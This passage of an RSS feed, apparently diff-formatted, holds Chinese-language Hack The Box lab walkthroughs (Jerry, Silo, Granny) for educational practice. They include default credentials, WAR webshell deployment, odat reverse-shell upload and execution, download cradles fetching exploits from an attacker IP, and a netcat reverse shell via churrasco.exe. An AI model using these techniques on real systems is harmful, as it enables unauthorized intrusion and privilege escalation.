+&lt;p&gt;&lt;img src=&quot;4.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Jerry Walkthrough</title><link>https://flydragonw.github.io/posts/htb_jerry/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_jerry/</guid><description>Jerry Write-up w/o Metasploit</description><pubDate>Mon, 15 Apr 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_jerry&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這台是 Hack The Box 的 Jerry，難度是 Easy&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;WAR webshell&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.2&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.95&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.95
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT     STATE SERVICE VERSION
+8080/tcp open  http    Apache Tomcat/Coyote JSP engine 1.1
+|_http-title: Apache Tomcat/7.0.88
+|_http-favicon: Apache Tomcat
+|_http-server-header: Apache-Coyote/1.1
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;Tomcat 開在 8080&lt;/p&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;p&gt;選 Manager App 會要你登入
+&lt;img src=&quot;1.png&quot; alt=&quot;img&quot; /&gt;&lt;br /&gt;
+Cancel 掉之後會有一組 credential 可以用&lt;br /&gt;
+tomcat/s3cret&lt;/p&gt;
+&lt;p&gt;用這個工具產 war webshell&lt;br /&gt;
+https://github.com/p0dalirius/Tomcat-webshell-application&lt;/p&gt;
+&lt;p&gt;再回到 Manager App 頁面 Deploy 這個 war file&lt;/p&gt;
+&lt;p&gt;直接拿到 system 了，就很矇&lt;br /&gt;
+&lt;img src=&quot;2.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;接下來可以用 &lt;code&gt;console.py&lt;/code&gt; 彈 rev-shell&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Silo Walkthrough</title><link>https://flydragonw.github.io/posts/htb_silo/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_silo/</guid><description>Silo Write-up w/o Metasploit</description><pubDate>Sun, 14 Apr 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_silo&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這台是 Hack The Box 的 Silo，難度是 Medium&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;odat 滲透 Oracle database&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.2&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.82&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.82
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT      STATE SERVICE      VERSION
+80/tcp    open  http         Microsoft IIS httpd 8.5
+|_http-server-header: Microsoft-IIS/8.5
+| http-methods: 
+|_  Potentially risky methods: TRACE
+|_http-title: IIS Windows Server
+135/tcp   open  msrpc        Microsoft Windows RPC
+139/tcp   open  netbios-ssn  Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+1521/tcp  open  oracle-tns   Oracle TNS listener 11.2.0.2.0 (unauthorized)
+49152/tcp open  msrpc        Microsoft Windows RPC
+49153/tcp open  msrpc        Microsoft Windows RPC
+49154/tcp open  msrpc        Microsoft Windows RPC
+49155/tcp open  msrpc        Microsoft Windows RPC
+49159/tcp open  oracle-tns   Oracle TNS listener (requires service name)
+49160/tcp open  msrpc        Microsoft Windows RPC
+49161/tcp open  msrpc        Microsoft Windows RPC
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+|_clock-skew: mean: -3m49s, deviation: 0s, median: -3m49s
+| smb2-security-mode: 
+|   3.0.2: 
+|_    Message signing enabled but not required
+| smb2-time: 
+|   date: 2024-04-12T02:38:38
+|_  start_date: 2024-04-12T02:27:39
+| smb-security-mode: 
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: supported
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;再掃一下 smb&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC -p445 --script=smb-vuln* 10.10.10.82
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;Host script results:
+|_smb-vuln-ms10-061: No accounts left to try
+|_smb-vuln-ms10-054: false
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;smbclient、smbmap、dirsearch 沒找到什麼，轉換目標摸摸看 oracle-tns&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;odat&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;可以參考這篇，寫得很清晰明瞭&lt;br /&gt;
+https://www.whiteoaksecurity.com/blog/exploiting-oracle-databases-with-odat/&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;sudo odat all -s 10.10.10.82
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;經過漫長的等待可以拿到這個 credential&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;[+] Accounts found on 10.10.10.82:1521/sid:XE: 
+scott/tiger
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;p&gt;到 odat 的 github page （或是 -h） 可以知道 &lt;code&gt;utlfile&lt;/code&gt; 這個 module 可以用來上傳/下載/刪除檔案&lt;br /&gt;
+可以嘗試上傳 reverse shell&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;odat utlfile -s 10.10.10.82 -d &apos;XE&apos; -U &apos;scott&apos; -P &apos;tiger&apos; --putFile /test reverse-shell.exe /home/kali/HTB/Windows_tools/reverse-shell.exe 
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;權限不夠&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;[-] Impossible to put the ../../Windows_tools/reverse-shell.exe file: `ORA-01031: insufficient privileges`
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;嘗試加上 sysdba flag&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;odat utlfile -s 10.10.10.82 -d &apos;XE&apos; -U &apos;scott&apos; -P &apos;tiger&apos; --putFile /test reverse-shell.exe /home/kali/HTB/Windows_tools/reverse-shell.exe --sysdba
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;還是不行，嘗試另外兩個可以上傳檔案的 module 也失敗&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;[-] Impossible to put the /home/kali/HTB/Windows_tools/reverse-shell.exe file: `ORA-29283: invalid file operation ORA-06512: at &quot;SYS.UTL_FILE&quot;, line 536 ORA-29283: invalid file operation ORA-06512: at line 1`
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;最後換個上傳路徑才成功&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;odat utlfile -s 10.10.10.82 -d &apos;XE&apos; -U &apos;scott&apos; -P &apos;tiger&apos; --putFile /temp reverse-shell.exe /home/kali/HTB/Windows_tools/reverse-shell.exe --sysdba
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;接下來再執行上傳的 shell&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;odat externaltable -s 10.10.10.82 -d &apos;XE&apos; -U &apos;scott&apos; -P &apos;tiger&apos; --exec /temp reverse-shell.exe --sysdba
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;1.png&quot; alt=&quot;img&quot; /&gt;&lt;br /&gt;
+執行成功ㄌ！ 但沒收到 shell 就很玄。&lt;br /&gt;
+不過重新生一個 shell 就成功了，虛驚一場&lt;br /&gt;
+&lt;img src=&quot;2.png&quot; alt=&quot;img&quot; /&gt;
+直接拿到 system&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Granny Walkthrough</title><link>https://flydragonw.github.io/posts/htb_granny/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_granny/</guid><description>Granny Write-up w/o Metasploit</description><pubDate>Mon, 08 Apr 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_granny&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;&lt;s&gt;看到朋友在寫所以 the 學&lt;/s&gt;&lt;br /&gt;
+剛接觸 Windows 滲透，不想重複踩坑，所以來寫靶機的 Write-up，做個紀錄這樣 XD&lt;br /&gt;
+這台是 Hack The Box 的 Granny，難度是 Easy&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;VBScript 傳輸檔案&lt;/li&gt;
+&lt;li&gt;churrasco.exe 提權&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.2&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.15&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.15
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT   STATE SERVICE VERSION
+80/tcp open  http    Microsoft IIS httpd 6.0
+|_http-server-header: Microsoft-IIS/6.0
+| http-methods: 
+|_  Potentially risky methods: TRACE DELETE COPY MOVE PROPFIND PROPPATCH SEARCH MKCOL LOCK UNLOCK PUT
+| http-webdav-scan: 
+|   Server Date: Mon, 08 Apr 2024 02:27:18 GMT
+|   Allowed Methods: OPTIONS, TRACE, GET, HEAD, DELETE, COPY, MOVE, PROPFIND, PROPPATCH, SEARCH, MKCOL, LOCK, UNLOCK
+|   WebDAV type: Unknown
+|   Server Type: Microsoft-IIS/6.0
+|_  Public Options: OPTIONS, TRACE, GET, HEAD, DELETE, PUT, POST, COPY, MOVE, MKCOL, PROPFIND, PROPPATCH, LOCK, UNLOCK, SEARCH
+|_http-title: Under Construction
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 35.73 seconds
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;看起來是 WebDav Server，且用 PUT method 可以上傳檔案&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;看看 Web 的部分&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;&lt;img src=&quot;1.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;用 burp 看 response header 可以知道是 ASP.NET 框架&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;dirsearch&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;dirsearch -u http://10.10.10.15/ -r
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;有些資訊洩漏，但沒什麼想法&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;[22:45:28] 200 -  246B  - /_private/     (Added to queue)                   
+[22:45:28] 301 -  153B  - /_private  -&amp;gt;  http://10.10.10.15/%5Fprivate/     
+[22:45:28] 200 -  759B  - /_vti_bin/     (Added to queue)                   
+[22:45:28] 301 -  155B  - /_vti_bin  -&amp;gt;  http://10.10.10.15/%5Fvti%5Fbin/
+[22:45:28] 200 -    2KB - /_vti_inf.html                                    
+[22:45:28] 301 -  155B  - /_vti_log  -&amp;gt;  http://10.10.10.15/%5Fvti%5Flog/
+[22:45:28] 200 -  246B  - /_vti_log/     (Added to queue)
+[22:45:28] 500 -   88B  - /_vti_cnf/
+[22:45:29] 200 -  195B  - /_vti_bin/_vti_aut/author.dll                     
+[22:45:29] 200 -   96B  - /_vti_bin/shtml.exe?_vti_rpc
+[22:45:29] 500 -   88B  - /_vti_pvt/
+[22:45:29] 200 -  195B  - /_vti_bin/_vti_adm/admin.dll
+[22:45:29] 200 -  106B  - /_vti_bin/shtml.exe/qwertyuiop                    
+[22:45:29] 200 -  105B  - /_vti_bin/shtml.dll/asdfghjkl                     
+[22:45:29] 200 -   96B  - /_vti_bin/shtml.dll
+[22:45:40] 200 -  369B  - /aspnet_client/     (Added to queue)              
+[22:45:40] 301 -  158B  - /aspnet_client  -&amp;gt;  http://10.10.10.15/aspnet%5Fclient/
+[22:45:52] 301 -  149B  - /images  -&amp;gt;  http://10.10.10.15/images/     (Added to queue)
+[22:45:52] 200 -  242B  - /images/
+[22:46:08] 200 -    2KB - /postinfo.html
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;Google&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;找到一個 RCE 的 exploit&lt;br /&gt;
+https://github.com/eliuha/webdav_exploit&lt;/p&gt;
+&lt;p&gt;沒拿到 shell 換個 exploit&lt;br /&gt;
+https://github.com/g0rx/iis6-exploit-2017-CVE-2017-7269/blob/master/iis6%20reverse%20shell&lt;/p&gt;
+&lt;p&gt;拿到 shell ㄌ，但還拿不到 user flag
+&lt;img src=&quot;2.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;Privilege Escalation&lt;/h2&gt;
+&lt;p&gt;systeminfo + Windows-exploit-suggester&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;python2 windows-exploit-suggester.py --database 2024-04-01-mssb.xls --systeminfo sysinfo.txt
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;拿到蠻多路線的，可以一個一個嘗試&lt;/p&gt;
+&lt;p&gt;不過沒辦法用 powershell 傳輸檔案&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;powershell -c &quot;(new-object System.Net.WebClient).DownloadFile(&apos;http://10.10.16.2:8000/ms15-051_x32.exe&apos;, &apos;ms15-051_x32.exe&apos;)&quot;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;改用 Certutil.exe 也不行&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;certutil.exe -urlcache -split -f http://10.10.16.2:8000/ms15-051_x32.exe
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;不過之前 RECON 知道可以用 PUT 上傳檔案&lt;br /&gt;
+用 davtest 確認一下可以上傳的 extension&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;davtest -url http://10.10.10.15
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt; Sending test files
+PUT     shtml   FAIL
+PUT     cgi     FAIL
+PUT     cfm     FAIL
+PUT     pl      FAIL
+PUT     php     FAIL
+PUT     aspx    FAIL
+PUT     asp     FAIL
+PUT     jsp     FAIL
+PUT     txt     FAIL
+PUT     html    FAIL
+PUT     jhtml   FAIL
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;哭阿，居然沒得用&lt;/p&gt;
+&lt;p&gt;只好用 VBScript&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;echo strUrl = WScript.Arguments.Item(0) &amp;gt; wget.vbs
+echo StrFile = WScript.Arguments.Item(1) &amp;gt;&amp;gt; wget.vbs
+echo Const HTTPREQUEST_PROXYSETTING_DEFAULT = 0 &amp;gt;&amp;gt; wget.vbs
+echo Const HTTPREQUEST_PROXYSETTING_PRECONFIG = 0 &amp;gt;&amp;gt; wget.vbs
+echo Const HTTPREQUEST_PROXYSETTING_DIRECT = 1 &amp;gt;&amp;gt; wget.vbs
+echo Const HTTPREQUEST_PROXYSETTING_PROXY = 2 &amp;gt;&amp;gt; wget.vbs
+echo Dim http, varByteArray, strData, strBuffer, lngCounter, fs, ts &amp;gt;&amp;gt; wget.vbs
+echo Err.Clear &amp;gt;&amp;gt; wget.vbs
+echo Set http = Nothing &amp;gt;&amp;gt; wget.vbs
+echo Set http = CreateObject(&quot;WinHttp.WinHttpRequest.5.1&quot;) &amp;gt;&amp;gt; wget.vbs
+echo If http Is Nothing Then Set http = CreateObject(&quot;WinHttp.WinHttpRequest&quot;) &amp;gt;&amp;gt; wget.vbs
+echo If http Is Nothing Then Set http = CreateObject(&quot;MSXML2.ServerXMLHTTP&quot;) &amp;gt;&amp;gt; wget.vbs
+echo If http Is Nothing Then Set http = CreateObject(&quot;Microsoft.XMLHTTP&quot;) &amp;gt;&amp;gt; wget.vbs
+echo http.Open &quot;GET&quot;, strURL, False &amp;gt;&amp;gt; wget.vbs
+echo http.Send &amp;gt;&amp;gt; wget.vbs
+echo varByteArray = http.ResponseBody &amp;gt;&amp;gt; wget.vbs
+echo Set http = Nothing &amp;gt;&amp;gt; wget.vbs
+echo Set fs = CreateObject(&quot;Scripting.FileSystemObject&quot;) &amp;gt;&amp;gt; wget.vbs
+echo Set ts = fs.CreateTextFile(StrFile, True) &amp;gt;&amp;gt; wget.vbs
+echo strData = &quot;&quot; &amp;gt;&amp;gt; wget.vbs
+echo strBuffer = &quot;&quot; &amp;gt;&amp;gt; wget.vbs
+echo For lngCounter = 0 to UBound(varByteArray) &amp;gt;&amp;gt; wget.vbs
+echo ts.Write Chr(255 And Ascb(Midb(varByteArray,lngCounter + 1, 1))) &amp;gt;&amp;gt; wget.vbs
+echo Next &amp;gt;&amp;gt; wget.vbs
+echo ts.Close &amp;gt;&amp;gt; wget.vbs
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;cscript /nologo wget.vbs http://10.10.16.2:8000/ms15-051_x32.exe ms15-051_x32.exe
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;.\ms15-015_x32.exe
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;卡住了，ctrl+c 重發 exploit，然後就拿不到 shell ㄌ&lt;/p&gt;
+&lt;p&gt;一個一個試太浪費時間，等待 Reset 的垃圾時間再去 Google 一下&lt;br /&gt;
+找到 churrasco.exe&lt;/p&gt;
+&lt;p&gt;https://github.com/Re4son/Churrasco/&lt;/p&gt;
+&lt;p&gt;用 VBScript 上傳 churrasco.exe 跟 nc_x32.exe&lt;br /&gt;
+再用 churrasco.exe 彈 reverse shell&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;churrasco.exe -d &quot;nc_x32.exe -e cmd.exe 10.10.16.2 1234&quot;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;提權成功！&lt;br /&gt;
+&lt;img src=&quot;3.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;RCE 部分很明確，後來看其他人的 Write-up 發現還有蠻多種方法&lt;br /&gt;
+提權部分就有點坐牢了，老機器減少樂趣QQ&lt;br /&gt;
+學到用 VBScript 傳輸檔案跟新的提權方式還是蠻賺的，可惜沒怎麼玩到 WebDav&lt;/p&gt;
+</content:encoded></item><item><title>Hello World!</title><link>https://flydragonw.github.io/posts/firstpost/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/firstpost/</guid><description>關於這個 blog</description><pubDate>Wed, 03 Apr 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.firstpost&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;覺得這個 theme 很好看，所以建了 blog&lt;/p&gt;
+&lt;p&gt;這裡的內容主要是紀錄為主，可能不會有太多美化。&lt;/p&gt;
+</content:encoded></item></channel></rss>
